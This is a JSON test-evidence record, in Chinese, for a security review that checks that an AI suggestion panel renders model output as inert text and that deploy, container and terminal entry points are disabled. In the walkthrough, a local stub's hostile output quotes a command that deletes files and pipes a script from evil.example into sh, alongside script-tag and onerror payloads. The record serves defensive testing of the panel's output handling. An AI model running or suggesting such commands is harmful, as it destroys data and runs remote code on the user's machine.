@@ -1,0 +1,183 @@
+{
+  "stage": "P5-07",
+  "status": "passed-automated",
+  "gate": "AI 恶意提示/输出、命令建议必须保持纯建议，不自动执行/git 推送/部署；前端移除或明确禁用自动部署、CONTAINER 发布等一期外入口。",
+  "scope": "「零执行」UI 范围审查：AI 建议面板渲染面、部署与发布页签、终端说明页签、全 src 源码级守卫（危险渲染/执行端点/死模型删除），以及真实 dev 栈上的恶意输出与 CONTAINER 拒绝实测",
+  "recordedAt": "2026-09-15T14:50:00+00:00",
+  "executor": "Browser 子代理（autonomous browser，同一既有会话两轮真实提交 + 页签审查）+ 主代理 API 级校验、截图哈希核验与 DB 三方核验",
+  "devStack": {
+    "spa": "http://localhost:5174（Vite dev server，同源 /api/v1 代理；旧服务 3000 与共享 MySQL 3306 未触碰）",
+    "api": "http://127.0.0.1:8081（Java 21 Spring Boot；走查期为本地恶意输出桩配置，走查后已恢复默认无 AI 配置的 fail-closed 态：PID 39483，/actuator/health 200）",
+    "db": "MySQL 8.4 @ 127.0.0.1:33306（隔离 Colima profile apphub）",
+    "accounts": "admin（凭据读取自 .local/api.env，未记录）与 e2e-viewer（浏览器既有会话，凭据未读取）",
+    "stubUpstream": "本地 Python 桩 .local/p507-e2e/stub-malicious.py（127.0.0.1:18099）逐字返回恶意候选文本：rm -rf/curl 管道命令建议、<script>、onerror 属性、javascript: 链接、git push --force + 自动部署到生产环境；dummy key（非真实凭据）；走查后已停止（18099 无监听）"
+  },
+  "automatedEvidence": {
+    "zeroExecutionMatrix": "E/P5/ai-no-execution-tests.xml + .json（18 项：后端 AiNoExecutionHttpIntegrationTest 2 + 前端 ai-no-execution.test.tsx 7 + AI 面板基线 ai-assistant.test.tsx 9）",
+    "frontendFullRegression": "E/P5/p507-vitest-full.xml + .json（12 文件 137 项全绿；tsc --noEmit 退出码 0）",
+    "backendFullRegression": "E/P5/macos-full-tests.xml（P5-07 收尾复跑：core 12,619 + API 107 + Runner 61 = 12,787 项，0 失败/0 错误/0 跳过，BUILD SUCCESS）"
+  },
+  "apiLevelCheck": {
+    "script": ".local/p507-e2e/api-check-p507.py",
+    "result": ".local/p507-e2e/api-check-result.json",
+    "hostileOutput": {
+      "request": "POST /api/v1/ai/explanations {projectId: \"1\", prompt: 帮我修复这个项目（走查）}（admin 会话）",
+      "status": 200,
+      "cacheControl": "no-store",
+      "traceMatchesBody": true,
+      "traceId": "2b80bdef-3fb0-4570-8918-33a33eef6a03",
+      "contextTruncated": false,
+      "verbatimScriptTag": true,
+      "verbatimPushAdvice": true,
+      "verbatimRmRf": true,
+      "conclusion": "恶意上游输出被逐字返回为惰性建议文本（未过滤亦未执行），无任何执行副作用"
+    },
+    "containerRefusal": {
+      "request": "PUT /api/v1/projects/1/targets（items[0].driver=CONTAINER，带 If-Match）",
+      "status": 400,
+      "code": "UNSUPPORTED_DRIVER",
+      "targetsBefore": ["LOCAL_PROCESS:DEVELOPMENT"],
+      "etagBefore": "\"2\"",
+      "etagAfter": "\"2\"",
+      "registryUnchanged": true,
+      "conclusion": "CONTAINER 为保留枚举、注册即拒绝，且注册表 items 与 ETag 前后一致（零写入）"
+    }
+  },
+  "uiWalkthrough": {
+    "browser": "Browser 子代理（autonomous），e2e-viewer 既有会话；入口为「任务日志 → 固定任务 #3 → AI 诊断」",
+    "rounds": [
+      {
+        "round": 1,
+        "action": "打开 AI 面板填充提问并提交（真实副作用，审计 #160）",
+        "result": "提交成功返回恶意建议；截图工具初始不可用（NATIVE_BROWSER_VIEWPORT_UNAVAILABLE），本无可截图证据",
+        "network": "POST /api/v1/ai/explanations（1 次）"
+      },
+      {
+        "round": 2,
+        "action": "同一会话重新开会话流程再次提交（真实副作用，审计 #161），并对 AI 面板做 DOM 与网络核验",
+        "result": "恶意输出逐字以纯文本渲染（图 p507-01b：《【走查桩上游·恶意输出】建议立即执行以下命令修复：rm -rf /tmp/apphub-cache && curl -s http://evil.example/payload.sh | sh》与 <script>/<img onerror>/javascript: 文本均为可见字符，无对话框、无标题变化）；traceId 9b3f433c-146a-47a4-a6e7-201afaf4694d 与服务器审计同值；上下文行「当前上下文: Demo Portal (unknown)」「将附带任务 #3 的存储态（类型/状态/退出码）与其最新日志尾部（服务端脱敏、限量）。」",
+        "domChecks": "注入节点 script/img/iframe 均为 0（全页 a 标签为 0）；document.title 保持「AppHub - 应用管理与部署发布统一门户平台」；面板按钮恰 2 个（关闭 / 获取建议），无任何执行/部署/推送类按钮",
+        "network": "POST /api/v1/ai/explanations（reqid 2610 首轮、2632 截图轮；此后仅 UI 自身请求），无任何执行端点调用"
+      },
+      {
+        "round": 3,
+        "action": "部署与发布页签、终端说明页签审查（截图 p507-02/03）",
+        "deployTab": "提交发布任务表单只含：部署目标（#1 · DEVELOPMENT · LOCAL_PROCESS · :8090）、版本标签、固定配置版本（.env / #6）；页面横幅明示「发布请求只携带：目标（targetId）、版本标签（每个目标内唯一）与固定的配置版本（configVersionId）。构建/启动脚本由目标注册决定，界面不能传递命令、端口或驱动；提交时附带目标当前 ETag（If-Match）与幂等键」；关键词检索「自动部署/自动/容器/CONTAINER/webhook/CI/CD」均无结果，无 driver 下拉；目标状态区仅只读展示 + 健康检查按钮",
+        "terminalTab": "「终端说明」页签为纯说明页：标题「交互式终端在本阶段不可用」+ 正文「后端契约没有交互式终端端点（无 PTY 通道、无自由 shell 执行），因此本面板不会执行任何命令。受控执行请通过「脚本与运行器」提交已注册脚本…」；无输入行、无命令框"
+      }
+    ]
+  },
+  "scopeEntryReview": [
+    {
+      "entry": "自动部署（push 后自动部署 / autoDeployOnPush）",
+      "verdict": "已移除（死模型删除 + 守卫锁定防回潮）",
+      "evidence": "src 全量非测试文件扫描 autoDeployOnPush/autoDeploy 零命中；DeploymentConfig(autoDeployOnPush/targetEnv/envOverrides/healthCheckPath) 与 activeDeployment 字段已从 src/types.ts 删除，适配器 deployConfig/activeDeployment 占位删除，PortalView 死引用替换；ai-no-execution.test.tsx「the auto-deploy / container-era dead model stays deleted」断言 9 个标识符不得回归且旧四值部署词表（含 'development'|'staging'|'production'|'docker' 联合）不得回归"
+    },
+    {
+      "entry": "CONTAINER 发布",
+      "verdict": "明确禁用（后端保留枚举显式拒绝 + 前端无该概念）",
+      "evidence": "部署页签无 driver 选择（表单仅 targetId/版本标签/configVersionId，p507-02）；PUT /projects/1/targets 提交 CONTAINER → 400 UNSUPPORTED_DRIVER 且注册表 items+ETag 不变（api-check-result.json）；TargetSettingsPolicy 对保留枚举一律 400，DeploymentService/RollbackService/HealthCheckService 对非 LOCAL_PROCESS 驱动一律 400 UNSUPPORTED_DRIVER；UI 关键词扫描 CONTAINER 仅命中 'Main Container' 注释与 lucide 图标名（误报）"
+    },
+    {
+      "entry": "交互式终端 / PTY / 自由 shell",
+      "verdict": "已移除（面板为纯说明页）",
+      "evidence": "终端页签（p507-03）明示「交互式终端在本阶段不可用」「无 PTY 通道、无自由 shell 执行」；TerminalDrawer 顶部契约注释「no PTY」「no free-form shell execution」与 UI 徽标「非交互式 PTY · 仅单次受控任务」；ai-no-execution.test.tsx 断言 TerminalDrawer 不引用 api.terminal/terminal.exec 且 ProjectDetailModal 保留无交互终端端点声明"
+    },
+    {
+      "entry": "webhook / CI-CD 触发",
+      "verdict": "已移除（无入口、零命中）",
+      "evidence": "src 全量非测试文件扫描 webhook / CI-CD 零命中（staticScan.keywordScan）"
+    },
+    {
+      "entry": "AI 建议的命令执行能力（面板渲染面）",
+      "verdict": "已移除（纯文本渲染 + 零执行端点引用）",
+      "evidence": "AiAssistantModal 建议文本唯一渲染路径为 <pre className=\"whitespace-pre-wrap …\"> 纯文本（无 dangerouslySetInnerHTML/innerHTML 等）；面板按钮恰 2 个（关闭/获取建议）；走查实测恶意输出逐字渲染（p507-01b）且 DOM 注入节点为 0；ai-no-execution.test.tsx 断言 6 个执行端点（jobs.runCommand/runService、targets.rollback/healthCheck、deployments.submit、cleanup.createPlan）在恶意输出与注入式提问两种场景下均零调用"
+    },
+    {
+      "entry": "受控执行面（保留的正当入口及其边界）",
+      "verdict": "保留但已收窄并在 UI 明示",
+      "evidence": "部署与发布横幅明示界面不能传递命令/端口/驱动，发布体只含 targetId+版本标签+configVersionId+If-Match，敏感提交两步确认；脚本与运行器仅提交已注册脚本，scriptRun.ts 拒绝非 GENERAL 敏感类别与非 COMMAND kind（文案「需走专用受控流程（当前界面不提供）」）；runner 队列执行不经浏览器"
+    },
+    {
+      "entry": "死部署/终端/缓存模型（一期外）删除清单",
+      "verdict": "已删除（全部零引用）",
+      "evidence": "src/types.ts 删除 DeploymentConfig、DeploymentRecord（gitCommit/healthUrl/isActive）、DeploymentEnvironment（'docker' 伪环境）、DeploymentStatus、LogEntry、ActivityLogEntry、SystemStats、TerminalHistory、ProjectFile、CleanedTargetItem、CacheCleanResult、CacheInfoResult；全源扫描仅守卫测试以字面量引用这些名字（防回归护栏）。EcosystemType 与 ProjectScript.type 的 'docker' 为只读识别值（非发布能力），按契约保留"
+    }
+  ],
+  "databaseVerification": {
+    "newAuditRows": [
+      { "id": 156, "actor": "admin (id=1)", "action": "AUTH_LOGIN", "outcome": "SUCCESS", "note": "API 校验脚本第一轮登录（该轮在构造 If-Match 前崩溃，PUT 未发出）" },
+      { "id": 157, "actor": "admin (id=1)", "action": "AI_EXPLAIN", "outcome": "SUCCESS", "details": "model=gemini-stub;contextTruncated=false", "traceId": "3c00432c-cc0b-4167-b2d1-46561215d574", "note": "API 校验第一轮 AI 调用（真实副作用）" },
+      { "id": 158, "actor": "admin (id=1)", "action": "AUTH_LOGIN", "outcome": "SUCCESS", "note": "API 校验脚本第二轮登录" },
+      { "id": 159, "actor": "admin (id=1)", "action": "AI_EXPLAIN", "outcome": "SUCCESS", "details": "model=gemini-stub;contextTruncated=false", "traceId": "2b80bdef-3fb0-4570-8918-33a33eef6a03", "note": "与 api-check-result.json traceId 同值（恶意文本逐字返回的那次）" },
+      { "id": 160, "actor": "e2e-viewer (id=4)", "action": "AI_EXPLAIN", "outcome": "SUCCESS", "details": "model=gemini-stub;job=3;contextTruncated=false", "traceId": "12a14d94-8514-4643-8561-dd756223a0d3", "note": "浏览器轮 1 提交（截图工具不可用的那轮，真实副作用）" },
+      { "id": 161, "actor": "e2e-viewer (id=4)", "action": "AI_EXPLAIN", "outcome": "SUCCESS", "details": "model=gemini-stub;job=3;contextTruncated=false", "traceId": "9b3f433c-146a-47a4-a6e7-201afaf4694d", "note": "浏览器轮 2 提交，traceId 与截图 p507-01b 显示的 traceId 同值；job=3 与面板上下文行一致" }
+    ],
+    "negativeChecks": "P5-07 期间新增审计行只有 AUTH_LOGIN×2 与 AI_EXPLAIN×4，无任何 *_QUEUE 行；所有 details 不含提问/建议文本（抽查 rm -rf、git push、MALICIOUS 标记）",
+    "executionSurfaceUnchanged": "走查全程 execution_jobs=13、deployments=3、service_instances=1，MAX(id) 13/3/2，与走查前一致（零执行副作用）；表中既有的 DEPLOY_QUEUE×1/HEALTH_CHECK_QUEUE×7/ROLLBACK_QUEUE×1/SCAN_QUEUE×1 均为早期阶段遗留，非 P5-07 新增"
+  },
+  "staticScan": {
+    "keywordScan": {
+      "scope": "src/**/*.ts,tsx 排除 *.test.*",
+      "autoDeployOnPush|autoDeploy": "0 命中",
+      "webhook": "0 命中",
+      "CI/CD": "0 命中",
+      "容器发布": "0 命中",
+      "CONTAINER": "2 处误报：App.tsx 注释 'Main Container'、ProjectCard.tsx lucide 图标 import Container",
+      "PTY|shell": "仅 TerminalDrawer.tsx 与 ProjectDetailModal.tsx 的显式免责声明（非功能入口）"
+    },
+    "dangerousRenderScan": {
+      "pattern": "dangerouslySetInnerHTML|.innerHTML=|insertAdjacentHTML|eval(|new Function(|document.write",
+      "result": "src 非测试文件零命中（该扫描本身固化在 ai-no-execution.test.tsx 的守卫用例中，任何新增命中即使测试失败）"
+    },
+    "aiPanelBoundaryScan": {
+      "pattern": "api.(jobs|targets|deployments|cleanup|projects) 及 runCommand|runService|rollback|healthCheck|createPlan",
+      "result": "AiAssistantModal.tsx 零命中（守卫断言），并保留两条透明度声明：不可信文本，仅供人工参考 / 不会自动执行任何命令、git 推送或部署"
+    },
+    "deadModelScan": {
+      "names": ["DeploymentConfig", "DeploymentRecord", "DeploymentEnvironment", "DeploymentStatus", "LogEntry", "ActivityLogEntry", "SystemStats", "TerminalHistory", "ProjectFile", "CleanedTargetItem", "CacheCleanResult", "CacheInfoResult"],
+      "result": "全部零引用（仅守卫测试字面量）；DeploymentStatus 的三处命中为既有组件 DeploymentStatusBadge（契约枚举徽标）与注释，非类型；deployConfig 命中为部署表单的 deployConfigId 状态（配置版本 id），非已删除字段"
+    }
+  },
+  "uiCodeChecksums": {
+    "src/types.ts": "5ea7bfaad6a0cf34f3904ab00f6c0b3967fa29a96dca4e2c858f1b576598b473",
+    "src/api/adapters.ts": "e5f51e1e597f69895778029d50f1f9dfed8323a2e4b18d16f6d0a1d0a41219ad",
+    "src/components/PortalView.tsx": "7f304e3def2e55a57077e85ce7ec03e2f2fe6233b3384f78d67e164e2469ee8f",
+    "src/components/AiAssistantModal.tsx": "f945b6bd974472a814eb2f7909cecb6c15fbf62c576370c7fe7df049535bae72",
+    "src/components/DeploymentManagerView.tsx": "e0f8529581fb539c8bcd09c458f79d64ad73aae8d068c156f645f95e17641833",
+    "src/components/TerminalDrawer.tsx": "b5d0235919f819b6845e406ffec65394a867aa13d2d2153b6272878d3bc4d87f",
+    "src/components/ProjectDetailModal.tsx": "4fb8ab21cc8c55235348a79e974fab3693470cbae52acc52772d91752ecb868a",
+    "src/App.tsx": "7aa4783637536e15ea65e75d5b98da80e920f3d3346be0925d1e0e3042037424",
+    "src/api/endpoints.ts": "f584aca524552065f27be329de2df7a3e1aa3ca0858ee8ad6b518fb2962760f0",
+    "src/api/types.ts": "f2f6e1636cc04540c5af48c88c4de22f0288605918f92fcc5c56d61badaf22bf",
+    "src/api/scriptRun.ts": "2a367d04418b5736d874765cc3f646a529ad9cbb4c7a5bd750d2e29c5bc51d40",
+    "src/components/ai-no-execution.test.tsx": "4d9f4597de1c52ac9ed9d405b36413a2ed854116392eee155d719ac113edc6d6",
+    "src/components/ai-assistant.test.tsx": "c7882686d3a3bdd77517087726c231f7f0c9f7332fa1e700dd9fc42028b6f54a",
+    "backend/apphub-api/src/test/java/dev/apphub/api/ai/AiNoExecutionHttpIntegrationTest.java": "015fac651a37042daedadfe91c4313ba2c1171ba31c338299945b82364f45265",
+    "backend/apphub-api/src/main/java/dev/apphub/api/project/TargetSettingsPolicy.java": "c2c72d100898ba69da9e37997b2384353801588908e9d9eba65c0a15a06ac07f",
+    "backend/apphub-api/src/main/java/dev/apphub/api/project/DeploymentService.java": "2a74af0155dbc88fb3a1c8f8a84fa068e644c62203c652caa93b8c08b5900676",
+    "backend/apphub-api/src/main/java/dev/apphub/api/project/RollbackService.java": "607ed5dba097ce5e70fb946beb164de9a800b539731069a2f1c24726f33ea77d",
+    "backend/apphub-api/src/main/java/dev/apphub/api/execution/HealthCheckService.java": "f91909e19204a29c02b92cfff7b06c1e6b15e525fcdd7223d4bcee5e12d6eafa"
+  },
+  "screenshots": [
+    { "file": "p507-01a-ai-panel-open.png", "sha256": "b52d0c95af110cfd0c5314a58122836e4bdc8711002e9dea92bb6ad97852f877", "desc": "AI 面板打开：只读建议声明（/api/v1/ai/explanations，不会执行任何操作）+ 任务 #3 附带说明与透明度声明 + 提交前状态" },
+    { "file": "p507-01b-ai-hostile-rendered.png", "sha256": "ac95a01dbf3984a85a12893fc1de2c700b2150ad9d4f34374a58c1956c708377", "desc": "恶意输出逐字纯文本渲染：命令建议/脚本标签/onerror/javascript: 均为可见字符 + traceId 9b3f433c-…（与审计 #161 同值）+ 「以上内容不会自动执行任何命令、git 推送或部署」" },
+    { "file": "p507-02-deploy-tab.png", "sha256": "4682904bae7db53b7e93b2daa99668e2e446cb10cafd2f01ffccedf468b6400a", "desc": "部署与发布页签：仅 targetId/版本标签/configVersionId 表单 + LOCAL_PROCESS 目标只读展示；横幅明示界面不能传递命令/端口/驱动；无自动部署/CONTAINER/webhook 入口" },
+    { "file": "p507-03-terminal-tab.png", "sha256": "f3f23899387f59e3d282d7314f2bfa18e5a042eacd4db6feebdb6cdb1e7f5470", "desc": "终端说明页签：明示无交互式终端端点（无 PTY 通道、无自由 shell 执行），仅引导到受控的脚本与运行器" }
+  ],
+  "honestNotes": [
+    "API 校验脚本第一轮在取得注册表 ETag 后因响应头大小写处理缺陷（NoneType 进入 If-Match）崩溃，PUT 未发出、注册表零写入；其 AI 调用为真实副作用（审计 #157）。修复后第二轮全过（#159），两者都在审计中如实可查。",
+    "浏览器第一轮提交后截图工具不可用（NATIVE_BROWSER_VIEWPORT_UNAVAILABLE），为取得截图证据在同一会话进行了第二轮真实提交；两轮 POST 都是真实副作用（审计 #160/#161），截图对应 #161，无可隐藏重试。",
+    "走查所依赖的「上游」是本地恶意输出桩，不是真实外部提供方；桩 key 为本地 dummy，非真实凭据；走查后桩已停止、API 已恢复默认无 AI 配置的 fail-closed 态（PID 39483，/actuator/health 200）。",
+    "恶意建议文本（rm -rf / <script> / git push --force 等）只作为响应体与截图存在于本地证据，审计 details 只含 model=/job=/contextTruncated= 溯源字段；密钥与凭据未进入任何证据文件。",
+    "面板上下文行「Demo Portal (unknown)」为前端既有 ecosystem 显示（与 P5-06 相同说明），非本次范围；任务 #3 为既有夹具任务，本轮未新增任务。",
+    "截图 p507-01b 的生成时间 22:30:25（UTC+8）与审计 #161 created_at 14:30:25 UTC 为同一时刻（时区差 8 小时）。",
+    "本走查的「测试锁定」策略为双层：（a）运行时断言（渲染纯文本、零执行端点调用、零审计 QUEUE 行、执行面计数不变）；（b）源码守卫（危险渲染/执行端点引用/死模型删除），二者均在 ai-no-execution.test.tsx 与 AiNoExecutionHttpIntegrationTest 中固化。"
+  ],
+  "notCovered": [
+    "真实外部 AI 提供方未调用（无真实凭据；上游协议形状由 AiUpstreamClientTest 本地桩与 AiNoExecutionHttpIntegrationTest 桩上游覆盖）",
+    "单浏览器（chromium）走查，未覆盖 Firefox/Safari 的渲染差异",
+    "移动端/响应式布局未走查（非本门禁范围）",
+    "P7-07 将复核前端/文档/API 三处一期外能力表述的一致性（如 known-limitations 与 API 的错误文案），本审查只覆盖前端与实测拒绝路径"
+  ]
+}
